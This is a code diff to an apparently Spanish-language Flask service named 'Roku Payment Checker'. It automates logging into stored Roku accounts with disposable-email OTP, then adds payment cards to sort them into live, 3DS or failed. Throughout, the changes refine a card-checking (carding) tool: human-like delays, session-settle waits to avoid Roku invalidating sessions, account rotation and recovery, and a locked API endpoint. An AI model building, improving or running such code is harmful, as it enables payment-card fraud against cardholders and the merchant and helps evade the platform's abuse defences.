@@ -5,6 +5,7 @@ import time
 import base64
 import logging
 import random
+import threading
 from datetime import datetime
 from flask import Flask, request, jsonify
 from flask_cors import CORS
@@ -23,6 +24,10 @@ SYNC_TOKEN = os.environ.get('SYNC_TOKEN', '')
 OTP_WAIT = int(os.environ.get('OTP_WAIT', '120'))
 MAX_RETRIES_PER_CARD = int(os.environ.get('MAX_RETRIES_PER_CARD', '2'))
 MAX_ACCOUNT_RETRIES = int(os.environ.get('MAX_ACCOUNT_RETRIES', '3'))
+
+# 🔥 Tiempos para evitar invalidación de sesión por re-hit inmediato
+POST_LOGIN_SETTLE = int(os.environ.get('POST_LOGIN_SETTLE', '10'))
+POST_REDIRECT_RETRY_WAIT = int(os.environ.get('POST_REDIRECT_RETRY_WAIT', '10'))
 
 BILLING_ADDRESS = "Av. Reforma 123"
 BILLING_CITY = "Ciudad de México"
@@ -58,6 +63,9 @@ checking_status = {
     'active': False, 'processed': 0, 'success': 0, 'error': 0,
     'current': '', 'results': [], 'thread': None
 }
+
+# 🔒 Anti-concurrencia: una sola verificación a la vez
+_check_lock = threading.Lock()
 
 
 # =====================================================================
@@ -520,7 +528,6 @@ class RokuPaymentChecker:
 
     def _has_success_signal(self, page, card_last4):
         """Señales de éxito VISIBLES (modal verde o tarjeta listada)."""
-        # 1) Modal de confirmación
         for pat in [
             r'se guard[óo] tu m[ée]todo de pago',
             r'se guardo tu metodo de pago',
@@ -529,7 +536,6 @@ class RokuPaymentChecker:
         ]:
             if self._visible_text(page, pat):
                 return True
-        # 2) Tarjeta listada visualmente con últimos 4
         try:
             loc = page.locator(
                 f"text=/[•●○▪▫◾◽*]{{2,}}\\s*{re.escape(card_last4)}/"
@@ -555,7 +561,6 @@ class RokuPaymentChecker:
         ]:
             if self._visible_text(page, pat):
                 return True
-        # role=alert visibles
         try:
             alerts = page.locator('[role="alert"]')
             for i in range(alerts.count()):
@@ -600,13 +605,12 @@ class RokuPaymentChecker:
           1) 3DS
           2) ÉXITO (modal verde / tarjeta listada)  ← PRIMERO
           3) ERROR visible (toast/alert)
-          4) Sin señal → UNKNOWN (no reintentar)
+          4) Sin señal → UNKNOWN (no reintentar en el caller)
         """
         logger.info(f"   ⏳ Esperando resultado para ****{card_last4}...")
-        # Dar tiempo al backend de Roku
         self._human_delay(3.0, 4.5)
 
-        # Esperar a que toasts viejos de error desaparezcan antes de chequear
+        # Esperar a que toasts viejos de error desaparezcan
         for _ in range(6):
             if not self._has_error_signal_visible(page):
                 break
@@ -614,17 +618,14 @@ class RokuPaymentChecker:
 
         start = time.time()
         while time.time() - start < timeout:
-            # 1) 3DS
             if self._detect_3ds(page):
                 logger.info("   ⚠️ 3DS detectado")
                 return '3DS'
 
-            # 2) ÉXITO primero
             if self._has_success_signal(page, card_last4):
                 logger.info("   ✅ Señal de éxito visible → LIVE")
                 return 'LIVE'
 
-            # 3) ERROR visible
             if self._has_error_signal_visible(page):
                 logger.warning("   ⚠️ Error visible → ERROR_TEMP")
                 try:
@@ -758,6 +759,11 @@ class RokuPaymentChecker:
         return False
 
     def _wait_login_outcome(self, page, email_client: MailTMEmail, timeout=150):
+        """
+        Espera a que el login complete.
+        🔥 Post-OTP: NO navega a /payment/account si ya estamos en una
+        página protegida (evita invalidar sesión con re-hits).
+        """
         start = time.time()
         otp_attempted = False
         otp_completed_at = None
@@ -791,14 +797,31 @@ class RokuPaymentChecker:
             if otp_completed_at and (time.time() - last_verify_at > 8):
                 last_verify_at = time.time()
                 try:
-                    logger.info("   🔍 Verificando sesión vía /payment/account...")
-                    page.goto(ROKU_PAYMENT_URL, wait_until='domcontentloaded', timeout=30000)
-                    time.sleep(2)
                     cur = page.url.lower()
+                    # 🔥 Solo navegar si estamos en login/OTP. Si ya estamos
+                    # en una página protegida, NO re-navegar (rompe sesión).
+                    needs_nav = ('signin' in cur or 'login' in cur or 'otp' in cur)
+
+                    if needs_nav:
+                        logger.info("   🔍 Aún en login/OTP → navegando a /payment/account...")
+                        page.goto(ROKU_PAYMENT_URL,
+                                  wait_until='domcontentloaded',
+                                  timeout=30000)
+                        time.sleep(3)
+                        cur = page.url.lower()
+                    else:
+                        logger.info(
+                            f"   🔍 Ya en página protegida ({page.url}), "
+                            f"solo refrescando estado..."
+                        )
+                        time.sleep(1)
+
                     if 'signin' not in cur and 'login' not in cur:
                         logger.info(f"   ✅ Login OK (verificado) → {page.url}")
                         return True
-                    logger.warning(f"   ⚠️ Aún no logueado (URL: {page.url}), reintentando...")
+                    logger.warning(
+                        f"   ⚠️ Aún no logueado (URL: {page.url}), reintentando..."
+                    )
                 except Exception as e:
                     logger.debug(f"   verify post-OTP: {e}")
 
@@ -991,21 +1014,53 @@ class RokuPaymentChecker:
         return self._wait_login_outcome(page, email_client, timeout=OTP_WAIT + 30)
 
     # ==================================================================
-    # PAYMENT FLOW — sin loop (UNKNOWN no reintenta)
+    # PAYMENT FLOW — sin recarga destructiva de /payment/account
     # ==================================================================
     def _process_payment(self, page, cards):
         PP = self.PAYMENT_PAUSE
         logger.info(f"💰 Iniciando flujo de pago ({len(cards)} tarjetas)...")
-        try:
-            page.goto(ROKU_PAYMENT_URL, wait_until="networkidle", timeout=60000)
-        except PlaywrightTimeout:
-            pass
 
+        current_url = (page.url or "").lower()
+        already_in_payment = 'payment/account' in current_url
+
+        if already_in_payment:
+            logger.info(
+                f"   ✅ Ya en /payment/account ({page.url}), NO recargar"
+            )
+            self._human_settle(page, seconds=3)
+        else:
+            logger.info(
+                f"   🌐 Navegando a {ROKU_PAYMENT_URL} (actual: {page.url})"
+            )
+            try:
+                page.goto(ROKU_PAYMENT_URL,
+                          wait_until="networkidle",
+                          timeout=60000)
+            except PlaywrightTimeout:
+                pass
+            self._human_settle(page, seconds=4)
+
+        # 🔥 Si Roku redirigió a login, esperar y reintentar UNA vez
         if 'signin' in page.url.lower() or 'login' in page.url.lower():
-            logger.error("❌ Sesión inválida (redirect a login)")
-            return []
+            logger.warning(
+                f"   ⚠️ Redirect a login tras settle. "
+                f"Esperando {POST_REDIRECT_RETRY_WAIT}s y reintentando..."
+            )
+            time.sleep(POST_REDIRECT_RETRY_WAIT)
+            try:
+                page.goto(ROKU_PAYMENT_URL,
+                          wait_until="domcontentloaded",
+                          timeout=60000)
+            except PlaywrightTimeout:
+                pass
+            self._human_settle(page, seconds=5)
 
-        self._human_settle(page, seconds=2)
+            if 'signin' in page.url.lower() or 'login' in page.url.lower():
+                logger.error(
+                    "❌ Sesión inválida persistente (redirect a login) — abortando"
+                )
+                return []
+            logger.info(f"   ✅ Retry OK → {page.url}")
 
         if not self._open_card_panel_normal(page):
             logger.error("❌ No se pudo abrir panel de tarjeta")
@@ -1070,7 +1125,9 @@ class RokuPaymentChecker:
                         continue
 
                     # ===== DETECTAR =====
-                    result = self._detect_payment_result(page, card_last4, timeout=20)
+                    result = self._detect_payment_result(
+                        page, card_last4, timeout=20
+                    )
                     logger.info(f"   📊 Resultado intento {attempt}: {result}")
 
                     if result == 'LIVE':
@@ -1173,15 +1230,25 @@ class RokuPaymentChecker:
 
                     if is_really_dead:
                         logger.warning("   ❌ Cuenta inválida en Roku → expired")
-                        account_store.mark_expired(email, "account_invalid_in_roku")
+                        account_store.mark_expired(
+                            email, "account_invalid_in_roku"
+                        )
                     else:
-                        logger.warning("   ⚠️ Login no completado → ready para reintento")
+                        logger.warning(
+                            "   ⚠️ Login no completado → ready para reintento"
+                        )
                         account_store.mark_ready(email, "login_retry_needed")
 
                     self._cleanup(page, context, browser, playwright)
                     continue
 
-                self._human_settle(page, seconds=2)
+                # 🔥 CLAVE: dejar que Roku asiente la sesión antes de tocar
+                #    /payment/account otra vez. Sin esto, Roku invalida sesión.
+                logger.info(
+                    f"⏳ Esperando {POST_LOGIN_SETTLE}s para estabilizar sesión..."
+                )
+                time.sleep(POST_LOGIN_SETTLE)
+                self._human_settle(page, seconds=3)
 
                 card_results = self._process_payment(page, cards)
 
@@ -1202,7 +1269,9 @@ class RokuPaymentChecker:
                         email, success=True, notes=f"cards={len(card_results)}"
                     )
                 else:
-                    account_store.mark_ready(email, notes="payment_all_unknown")
+                    account_store.mark_ready(
+                        email, notes="payment_all_unknown"
+                    )
 
                 return {
                     'success': any_determined,
@@ -1237,7 +1306,7 @@ def index():
     return jsonify({
         "status": "online",
         "service": "Roku Payment Checker (Mail.tm OTP)",
-        "version": "5.3",
+        "version": "5.4",
         "mode": "checker-only",
         "engine": "chromium",
         "provider": "mail.tm",
@@ -1249,6 +1318,7 @@ def index():
             "accounts_export": "GET /api/accounts/export",
             "accounts_reset_in_use": "POST /api/accounts/reset-in-use",
             "accounts_reset_expired": "POST /api/accounts/reset-expired",
+            "accounts_recover_stale": "POST /api/accounts/recover-stale {minutes}",
             "health": "GET /api/health",
         },
     })
@@ -1258,7 +1328,7 @@ def index():
 def health_check():
     return jsonify({
         'status': 'online',
-        'version': '5.3',
+        'version': '5.4',
         'mode': 'checker-only',
         'engine': 'chromium',
         'provider': 'mail.tm',
@@ -1320,6 +1390,19 @@ def reset_expired_endpoint():
     return jsonify({'success': True, 'reset': n})
 
 
+@app.route('/api/accounts/recover-stale', methods=['POST'])
+def recover_stale_endpoint():
+    data = request.json or {}
+    minutes = int(data.get('minutes', 5))
+    n = account_store.recover_stale_in_use(minutes=minutes)
+    logger.info(f"🔄 recover-stale({minutes}min) → {n} recuperadas")
+    return jsonify({
+        'success': True,
+        'recovered': n,
+        'stats': account_store.stats(),
+    })
+
+
 @app.route('/api/check-card', methods=['POST'])
 def check_card():
     data = request.json or {}
@@ -1340,12 +1423,43 @@ def check_card():
             'message': 'Sin tarjetas a procesar', 'response': {},
         }), 400
 
-    logger.info(f"🌐 [check-card] {len(cards_to_process)} tarjeta(s) | stats={account_store.stats()}")
+    # 🔒 Anti-concurrencia: si ya hay uno en curso, rechaza con 429
+    if not _check_lock.acquire(blocking=False):
+        logger.warning("⏳ check-card rechazado: ya hay uno en progreso")
+        return jsonify({
+            'success': False,
+            'status': 'BUSY',
+            'message': 'Ya hay una verificación en progreso. Espera a que termine.',
+            'response': {},
+        }), 429
+
     try:
+        # 🛡️ Pre-check: recuperar cuentas stale y verificar disponibilidad
+        account_store.recover_stale_in_use(minutes=10)
+        ready_accounts = [
+            a for a in account_store.list_accounts()
+            if a.get('status') == 'ready'
+        ]
+        if not ready_accounts:
+            logger.warning(
+                f"❌ Sin cuentas ready. Stats: {account_store.stats()}"
+            )
+            return jsonify({
+                'success': False,
+                'status': 'NO_ACCOUNTS',
+                'message': 'No hay cuentas ready. Importa o resetea cuentas primero.',
+                'response': {},
+            }), 409
+
+        logger.info(
+            f"🌐 [check-card] {len(cards_to_process)} tarjeta(s) | "
+            f"stats={account_store.stats()}"
+        )
         checker = RokuPaymentChecker(headless=HEADLESS)
         result = checker.check_cards_with_stored(cards_to_process)
         result['amount'] = amount
         return jsonify(result)
+
     except Exception as e:
         logger.error(f"❌ [check-card] Excepción: {e}")
         return jsonify({
@@ -1353,12 +1467,36 @@ def check_card():
             'message': f'Excepción: {str(e)[:200]}', 'response': {},
         }), 500
 
+    finally:
+        _check_lock.release()
 
+
+# ================================================================
+# BOOT
+# ================================================================
 if __name__ == '__main__':
     port = int(os.environ.get('PORT', 8080))
-    logger.info(f"🚀 Producción v5.3 (Mail.tm) puerto {port} | Headless: {HEADLESS}")
+    logger.info(
+        f"🚀 Producción v5.4 (Mail.tm) puerto {port} | Headless: {HEADLESS}"
+    )
+
+    # 🛡️ Recuperar cuentas atascadas de arranques previos
+    try:
+        recovered = account_store.recover_stale_in_use(minutes=5)
+        if recovered:
+            logger.warning(
+                f"🔄 Recuperadas {recovered} cuentas atascadas en 'in_use'"
+            )
+    except Exception as e:
+        logger.warning(f"⚠️ No se pudo recuperar cuentas stale: {e}")
+
     logger.info(f"📦 Store: {os.path.abspath(account_store.STORE_FILE)}")
     logger.info(f"📊 Stats: {account_store.stats()}")
-    logger.info(f"🔐 SYNC_TOKEN: {'✅ configurado' if SYNC_TOKEN else '⚠️ FALTA (import deshabilitado)'}")
+    logger.info(
+        f"🔐 SYNC_TOKEN: "
+        f"{'✅ configurado' if SYNC_TOKEN else '⚠️ FALTA (import deshabilitado)'}"
+    )
     logger.info(f"📧 Mail.tm: ✅ listo (sin API key)")
+    logger.info(f"⏱️ POST_LOGIN_SETTLE={POST_LOGIN_SETTLE}s")
+    logger.info(f"⏱️ POST_REDIRECT_RETRY_WAIT={POST_REDIRECT_RETRY_WAIT}s")
     app.run(host='0.0.0.0', port=port)
